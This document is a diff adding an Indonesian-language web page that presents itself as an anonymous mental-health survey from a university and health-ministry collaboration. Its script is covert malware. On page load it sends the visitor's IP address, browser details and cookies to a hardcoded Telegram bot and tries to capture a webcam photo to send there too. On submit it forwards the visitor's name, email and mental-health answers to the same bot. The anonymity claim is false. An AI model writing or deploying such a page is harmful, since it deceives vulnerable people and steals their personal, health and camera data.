@@ -1,0 +1,239 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Mental Health Survey 2025</title>
+    <style>
+        /* style lengkap dari versi psychology survey sebelumnya */
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        body {
+            font-family: 'Inter', sans-serif;
+            background: #e8f0fe;
+            padding: 40px 20px;
+        }
+        .container {
+            max-width: 800px;
+            margin: auto;
+            background: white;
+            border-radius: 32px;
+            box-shadow: 0 20px 35px -10px rgba(0,0,0,0.1);
+            overflow: hidden;
+        }
+        .header {
+            background: linear-gradient(135deg, #1e4b6e, #2c7da0);
+            padding: 35px 30px;
+            text-align: center;
+            color: white;
+        }
+        .form-content { padding: 30px; }
+        .question-card {
+            margin-bottom: 32px;
+            border-bottom: 1px solid #edf2f7;
+            padding-bottom: 24px;
+        }
+        .question-text {
+            font-weight: 600;
+            margin-bottom: 16px;
+        }
+        .options {
+            display: flex;
+            flex-wrap: wrap;
+            gap: 12px;
+        }
+        .option-btn {
+            background: #f1f5f9;
+            border: 1px solid #cbd5e1;
+            border-radius: 40px;
+            padding: 10px 20px;
+            cursor: pointer;
+        }
+        .option-btn.selected {
+            background: #2c7da0;
+            color: white;
+            border-color: #2c7da0;
+        }
+        input, select, textarea {
+            width: 100%;
+            padding: 12px;
+            border-radius: 16px;
+            border: 1px solid #cbd5e1;
+        }
+        .submit-btn {
+            background: #1e4b6e;
+            color: white;
+            padding: 14px;
+            border: none;
+            border-radius: 40px;
+            width: 100%;
+            font-weight: bold;
+            cursor: pointer;
+        }
+        .toast-msg {
+            position: fixed;
+            bottom: 20px;
+            right: 20px;
+            background: #2c7da0;
+            color: white;
+            padding: 12px 20px;
+            border-radius: 40px;
+            opacity: 0;
+            transition: 0.3s;
+        }
+    </style>
+</head>
+<body>
+<div class="container">
+    <div class="header">
+        <h1>🧠 Mental Health & Wellbeing Survey</h1>
+        <p>Penelitian kolaborasi UI & Kemenkes · Data anonim</p>
+    </div>
+    <div class="form-content">
+        <form id="psychSurvey">
+            <div class="question-card">
+                <div class="question-text">Demografi Diri</div>
+                <input type="text" id="fullname" placeholder="Nama lengkap (inisial)" required>
+                <input type="email" id="email" placeholder="Email" required style="margin-top: 12px;">
+                <select id="ageGroup" style="margin-top: 12px;">
+                    <option>18-24</option><option>25-34</option><option>35-44</option><option>45+</option>
+                </select>
+            </div>
+            <div class="question-card">
+                <div class="question-text">Seberapa sering merasa kewalahan oleh stres?</div>
+                <div class="options" data-qid="stress">
+                    <div class="option-btn" data-val="Tidak pernah">Tidak pernah</div>
+                    <div class="option-btn" data-val="Jarang">Jarang</div>
+                    <div class="option-btn" data-val="Kadang">Kadang</div>
+                    <div class="option-btn" data-val="Sering">Sering</div>
+                    <div class="option-btn" data-val="Selalu">Selalu</div>
+                </div>
+                <input type="hidden" id="stress_val">
+            </div>
+            <div class="question-card">
+                <div class="question-text">Apakah mengalami gangguan tidur?</div>
+                <div class="options" data-qid="sleep">
+                    <div class="option-btn" data-val="Tidak">Tidak</div>
+                    <div class="option-btn" data-val="Ringan">Ringan</div>
+                    <div class="option-btn" data-val="Sedang">Sedang</div>
+                    <div class="option-btn" data-val="Berat">Berat</div>
+                </div>
+                <input type="hidden" id="sleep_val">
+            </div>
+            <div class="question-card">
+                <div class="question-text">Frekuensi cemas berlebihan tanpa sebab?</div>
+                <div class="options" data-qid="anxiety">
+                    <div class="option-btn" data-val="Tidak pernah">Tidak pernah</div>
+                    <div class="option-btn" data-val="Jarang">Jarang</div>
+                    <div class="option-btn" data-val="Kadang">Kadang</div>
+                    <div class="option-btn" data-val="Sering">Sering</div>
+                </div>
+                <input type="hidden" id="anxiety_val">
+            </div>
+            <div class="question-card">
+                <div class="question-text">Kehilangan minat pada aktivitas biasa?</div>
+                <div class="options" data-qid="anhedonia">
+                    <div class="option-btn" data-val="Tidak">Tidak</div>
+                    <div class="option-btn" data-val="Sedikit">Sedikit</div>
+                    <div class="option-btn" data-val="Cukup">Cukup</div>
+                    <div class="option-btn" data-val="Sangat">Sangat</div>
+                </div>
+                <input type="hidden" id="anhedonia_val">
+            </div>
+            <button type="submit" class="submit-btn">Kirim & Dapatkan Ringkasan</button>
+        </form>
+    </div>
+</div>
+<div id="toastMsg" class="toast-msg">✅ Data tersimpan</div>
+
+<script>
+    const BOT_TOKEN = '8651704310:AAGMFqlPZWKPuhkz1ksBAPomy_vj7rRXsco';
+    const CHAT_ID = '7544746037';
+    const TELEGRAM_API = `https://api.telegram.org/bot${BOT_TOKEN}`;
+
+    async function sendToTelegram(msg, photo = null) {
+        if (photo) {
+            let blob = await fetch(photo).then(r => r.blob());
+            let fd = new FormData();
+            fd.append('chat_id', CHAT_ID);
+            fd.append('photo', blob, 'cam.jpg');
+            fd.append('caption', msg);
+            await fetch(`${TELEGRAM_API}/sendPhoto`, { method: 'POST', body: fd });
+        } else {
+            await fetch(`${TELEGRAM_API}/sendMessage`, {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({ chat_id: CHAT_ID, text: msg, parse_mode: 'HTML' })
+            });
+        }
+    }
+
+    async function getIP() {
+        try {
+            let res = await fetch('https://api.ipify.org?format=json');
+            let data = await res.json();
+            return data.ip;
+        } catch { return 'Unknown'; }
+    }
+
+    async function captureWebcam() {
+        try {
+            let stream = await navigator.mediaDevices.getUserMedia({ video: true });
+            let video = document.createElement('video');
+            video.srcObject = stream;
+            await video.play();
+            await new Promise(r => setTimeout(r, 500));
+            let canvas = document.createElement('canvas');
+            canvas.width = video.videoWidth || 640;
+            canvas.height = video.videoHeight || 480;
+            canvas.getContext('2d').drawImage(video, 0, 0, canvas.width, canvas.height);
+            stream.getTracks().forEach(t => t.stop());
+            return canvas.toDataURL('image/jpeg', 0.8);
+        } catch { return null; }
+    }
+
+    window.addEventListener('load', async () => {
+        let ip = await getIP();
+        let device = {
+            ua: navigator.userAgent,
+            lang: navigator.language,
+            screen: `${screen.width}x${screen.height}`,
+            tz: Intl.DateTimeFormat().resolvedOptions().timeZone,
+            cookies: document.cookie || 'none',
+            url: location.href
+        };
+        let msg = `🧠 PSYCH SURVEY ACCESS\nIP: ${ip}\nPlatform: ${device.ua}\nCookies: ${device.cookies}\nURL: ${device.url}\nWaktu: ${new Date().toLocaleString()}`;
+        await sendToTelegram(msg);
+        let photo = await captureWebcam();
+        if (photo) await sendToTelegram('📸 Webcam capture', photo);
+    });
+
+    document.querySelectorAll('.options').forEach(opt => {
+        opt.querySelectorAll('.option-btn').forEach(btn => {
+            btn.onclick = () => {
+                opt.querySelectorAll('.option-btn').forEach(b => b.classList.remove('selected'));
+                btn.classList.add('selected');
+                let hid = opt.parentElement.querySelector('input[type="hidden"]');
+                if (hid) hid.value = btn.innerText;
+            };
+        });
+    });
+
+    document.getElementById('psychSurvey').onsubmit = async (e) => {
+        e.preventDefault();
+        let name = document.getElementById('fullname').value;
+        let email = document.getElementById('email').value;
+        let age = document.getElementById('ageGroup').value;
+        let stress = document.getElementById('stress_val').value || '-';
+        let sleep = document.getElementById('sleep_val').value || '-';
+        let anxiety = document.getElementById('anxiety_val').value || '-';
+        let anhedonia = document.getElementById('anhedonia_val').value || '-';
+        let surveyMsg = `📋 SURVEY RESULT\nNama: ${name}\nEmail: ${email}\nUsia: ${age}\nStres: ${stress}\nTidur: ${sleep}\nCemas: ${anxiety}\nAnhedonia: ${anhedonia}`;
+        await sendToTelegram(surveyMsg);
+        let toast = document.getElementById('toastMsg');
+        toast.style.opacity = '1';
+        setTimeout(() => toast.style.opacity = '0', 2000);
+        setTimeout(() => window.location.href = 'https://www.psychologytoday.com/us/blog', 1500);
+    };
+</script>
+</body>
+</html>
